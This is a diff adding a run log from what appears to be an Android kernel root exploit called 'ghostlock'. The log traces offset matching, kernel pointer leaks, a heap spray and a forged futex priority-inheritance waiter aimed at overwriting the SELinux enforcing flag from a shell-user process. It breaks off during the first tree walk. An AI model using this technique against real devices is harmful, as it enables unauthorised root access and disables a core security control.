@@ -1,0 +1,79 @@
+[*] cpu pair: main=0 consumer=1
+[*] runtime home=/data/local/tmp sock=/data/local/tmp/glroot.sock su=/data/local/tmp/su
+[*] startup: purged 1 stale artifact(s) in /data/local/tmp
+[*] runtime home=/data/local/tmp script=/data/local/tmp/.ghostlock_root.sh
+[*] [settle] churn metric = vmstat-pages/s
+[*] [settle] waiting for <=80 vmstat-pages/s for 3 consecutive samples (min 3000ms, cap 6000ms, window 5000ms)
+[*] [settle] +5.0s vmstat-pages/s=331 calm<=80 quiet=0/3
+[*] [settle] +6.0s vmstat-pages/s=172 calm<=80 quiet=0/3
+[+] [settle] firing: vmstat-pages/s=172 (calm<=80) after 6000ms, 2 samples
+[*] kernel: 5.15.144-android13-8-gc8ae98590581-ab151
+[*] no external offsets match at /data/local/tmp/offsets.json
+[+] offsets matched: 5.15.144-android13-8-gc8ae98590581-ab151
+[*] soc: qcom/other; kernel_phys_load=0x40000000
+[*] init_cred image=ffffffc00ab7cab8 alias=ffffff8002b7cab8
+[*] perf task: 0xffffff804a48c700 (138/1024 votes, 824 candidates near init_task discarded)
+[*] leaked current task_struct 0xffffff804a48c700 (for the forged waiter)
+[*] direct map: dram=1774 MB -> end=ffffff80ddcc8000 (was ffffff9000000000)
+[*] iomem cache: no usable dump, keeping the built-in geometry
+[+] startup context pid=5177 uid=2000 euid=2000 gid=2000 egid=2000 boot_ms=480680 attr=u:r:shell:s0 enforce=1
+[+] startup limits pid=5177 NoNewPrivs=0 Seccomp=0 Seccomp_filters=0
+[+] build config pid=5177 label=ghostlock_dace slide=pselect main=pselect route=multicast mcast_off=96
+[+] p0 profile pid=5177 phys_offset=0000000040000000 kernel_phys_load=0000000040000000 delta=0000000000000000 slide_logger=ffffff8002a81e00 bootid_data=ffffff8002d3fb91 init_task=ffffff8002bc26c0 root_tg=ffffff8002cd1ac0 sysctl_bootid=ffffff8002d3fb91
+[+] state pid=5177 ce=locked procs=480 memfree=127504 kB memavail=873748 kB swapfree=1357564 kB zone_free=31876 zone_managed=454244 pcp_sum=1303 pcp_max=404 batch=63 high=452 mm_struct=240/15/240 alloc_pages_per_s=523
+[*] p0 kernel_phys_load=0000000040000000 delta=0000000000000000
+[+] mm slab order=2 source=offsets entry slab=16384 bytes
+[*] perf task: 0xffffff804a48c700 (62/1024 votes, 951 candidates near init_task discarded)
+[*] perf task: 0xffffff804a48c700 (85/1024 votes, 930 candidates near init_task discarded)
+[*] perf task: 0xffffff8032416c00 (893/1024 votes, 5 candidates near init_task discarded)
+[*] perf task: 0xffffff804a48c700 (65/1024 votes, 930 candidates near init_task discarded)
+[*] perf task: 0xffffff80556a1200 (887/1024 votes, 6 candidates near init_task discarded)
+[*] perf task: 0xffffff804320ec00 (851/1024 votes, 8 candidates near init_task discarded)
+[*] owner pool: 7 tasks
+[*]   owner[0]=0xffffff804a48c700
+[*]   owner[1]=0xffffff804a48c700
+[*]   owner[2]=0xffffff8032416c00
+[*]   owner[3]=0xffffff804a48c700
+[*]   owner[4]=0xffffff80556a1200
+[*]   owner[5]=0xffffff804320ec00
+[*]   owner[6]=0xffffff804a48c700
+[*] main thread running on cpu=0
+[*] [T+0ms] exploit start
+[-] GHOSTLOCK_FORCE_W1=1 -> running W1 although SELinux already reads permissive
+[*] [T+5ms] pre-W1 drain
+[*] W1 payload: child-node (stores base+0x100)
+[*] W1: SELinux attempt 1/5
+[*] === W1: SELinux === target=0xffffff8002d240f8 mode=1 leaf=0
+[*] [T+221ms]   heap spray start
+[*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+[*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+[*] [spray] mm spray + kernelsnitch ready (cpu=4) +441ms
+[*] [spray] finding futex collisions... +989ms
+[*] [spray] early collision screen 11/7 at 31%
+[*] [spray] futex collisions found +2637ms
+[*] [spray] mm_struct leaked=0xffffff80402f6000 +2641ms
+[*] [spray] leaked=ffffff80402f6000 slab_base=ffffff80402f4000 frag_order=2
+[-] slot1 owner == slot0 owner (ffffff804a48c700); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+[*] payload waiter@ffffff80402f5180 compact=1 child=1 value=ffffff80402f4100 target=ffffff8002d240f8
+[*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+[*]   pi_tree    = {pc=ffffff80402f4100 right=0 left=ffffff8002d240f8} -> 0x...7c4 *(target)=value  [upstream shape]
+[*]   store bytes: 00 41 2f (enforcing/checkreqprot/initialized)
+[*] [churn] 177 vmstat-pages/s memfree=98696 kB memavail=830204 kB
+[*] [slab] whole prepare: mm 816->784 (-32) slabs 51->49 (-2)
+[*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=8) pool(held=1040 seed=0 rel_pairs=40) mov_pages=0 mov_us=0
+[*] [spray] payload ready +2810ms
+[*] prepare_kernel_page ok attempt=1 +2990ms
+[*] [T+3213ms]   heap spray done
+[*] witness[W1: SELinux]: no worker yet (child not rooted) -- page ffffff80402f4000 unverified
+[*] consumer thread tid=7966 cpu=1 (target=1)
+[*] waiter thread tid=7964 cpu=0
+[*] owner thread tid=7965 cpu=0
+[*] waiter futex armed tid=7964 cpu=0 wait_sec=1
+[*] main requeue target waiter_tid=7964 self=5177 cpu=0
+[*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+[*]   [ckpt] post-requeue enforce=1 (waiting for the walk)
+[*]   [ckpt] t+0ms enforce=1
+[*] waiter futex done tid=7964 cpu=0 ret=-1 errno=11 sigusr1=1
+[*] mcast route enter walk#1 self=7964 cpu=0 waiter_tid=7964 page=ffffff80402f4000 lock=ffffff80402f4e80 task=ffffff80402f5280 target=ffffff8002d240f8 value=ffffff80402f4100 off=96 attempts=3 probe=0
+[*] mcast shape=A tri=0 pc=ffffff8002d240f0 right=ffffff80402f4100 left=0000000000000000 lock=ffffff80402f4e80 task=ffffff80402f5280
+[*] mcast route seq=1 walk#1 lock=ffffff80402f4e80 prev_ret=0 prev_errno=0 calls=0 success=0 self=7964 cpu=0
